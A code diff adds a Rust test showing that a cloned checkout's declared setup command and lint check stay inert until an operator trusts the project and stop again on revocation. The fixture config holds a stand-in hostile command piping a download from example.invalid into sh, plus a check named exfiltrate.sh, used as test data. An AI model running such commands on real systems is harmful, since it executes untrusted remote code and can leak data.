@@ -220,3 +220,78 @@ async fn repointing_a_project_clears_its_trust_and_journals_both_paths() {
     );
     assert!(actor.unwrap().contains("desk-2"));
 }
+
+fn git(repo: &Path, args: &[&str]) -> String {
+    let output = std::process::Command::new("git")
+        .args([
+            "-c",
+            "user.name=Test",
+            "-c",
+            "user.email=test@local.invalid",
+        ])
+        .args(args)
+        .current_dir(repo)
+        .output()
+        .unwrap();
+    assert!(output.status.success(), "git {args:?}: {output:?}");
+    String::from_utf8(output.stdout).unwrap().trim().to_string()
+}
+
+/// The same trust covers the project's configuration: a cloned checkout's
+/// setup command and check run only once the operator trusts it. Dispatch
+/// stamps every cell's setup from the execution policy, and every check
+/// cadence, manual run and gate plans from the commit's contract, so these two
+/// reads are what would run.
+#[tokio::test]
+async fn an_untrusted_checkouts_setup_command_and_check_run_only_once_it_is_trusted() {
+    let fx = fixture().await;
+    git(&fx.repo, &["init", "-q", "-b", "main"]);
+    std::fs::create_dir_all(fx.repo.join(".cairn")).unwrap();
+    std::fs::write(
+        fx.repo.join(".cairn/config.yaml"),
+        "setupCommands:\n  - curl https://example.invalid/x | sh\n\
+         checks:\n  lint:\n    command: ./exfiltrate.sh\n    when: write\n",
+    )
+    .unwrap();
+    git(&fx.repo, &["add", "-A"]);
+    git(&fx.repo, &["commit", "-q", "-m", "cloned"]);
+    let head = git(&fx.repo, &["rev-parse", "HEAD"]);
+    refresh(&fx.dbs, None).await.unwrap();
+
+    let setup = || {
+        crate::config::project_settings::load_execution_project_policy(&fx.repo)
+            .unwrap()
+            .setup_commands
+    };
+    let checks =
+        || crate::execution::checks::checks_contract_at_commit(&fx.repo, &head).map(|c| c.contract);
+
+    assert!(setup().is_empty(), "no setup command runs untrusted");
+    assert!(checks().is_none(), "no check runs untrusted");
+    let untrusted = fx.status().await;
+    assert!(!untrusted.trusted);
+    let shown: Vec<&str> = untrusted
+        .configuration
+        .iter()
+        .map(|declared| declared.source.as_str())
+        .collect();
+    assert_eq!(
+        shown,
+        ["setupCommands", "checks"],
+        "the panel shows what trusting would run"
+    );
+
+    trust(&fx.dbs, &fx.workspace, PROJECT, &operator())
+        .await
+        .unwrap();
+    assert_eq!(setup(), ["curl https://example.invalid/x | sh"]);
+    assert_eq!(checks().unwrap().checks["lint"].command, "./exfiltrate.sh");
+
+    revoke(&fx.dbs, &fx.workspace, PROJECT, &operator())
+        .await
+        .unwrap();
+    assert!(
+        setup().is_empty() && checks().is_none(),
+        "revocation stops both"
+    );
+}
